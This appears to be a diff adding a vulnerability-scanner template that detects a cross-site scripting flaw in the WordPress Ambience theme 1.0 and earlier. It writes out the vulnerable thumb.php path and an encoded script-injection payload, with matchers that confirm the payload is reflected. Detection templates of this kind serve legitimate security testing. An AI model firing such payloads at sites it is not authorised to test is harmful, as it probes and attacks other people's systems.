@@ -1,0 +1,49 @@
+id: wp-ambience-xss
+name: WordPress Ambience Theme <=1.0 - Cross-Site Scripting
+author: daffainfo
+severity: medium
+description: WordPress Ambience Theme 1.0 and earlier was affected by a cross-site scripting vulnerability.
+tags:
+- wp-plugin
+- wp
+- edb
+- wpscan
+- wordpress
+- xss
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/38568
+- https://wpscan.com/vulnerability/c465e5c1-fe43-40e9-894a-97b8ac462381
+info:
+  cwe-id: CWE-80
+  cvss-score: 5.4
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:L/UI:R/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+requests:
+- method: GET
+  path:
+  - /
+  redirects: false
+- method: GET
+  path:
+  - /wp-content/themes/ambience/thumb.php?src=%3Cbody%20onload%3Dalert(1)%3E.jpg
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - <body onload=alert(1)>
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(body_1, "/wp-content/themes/ambience/")
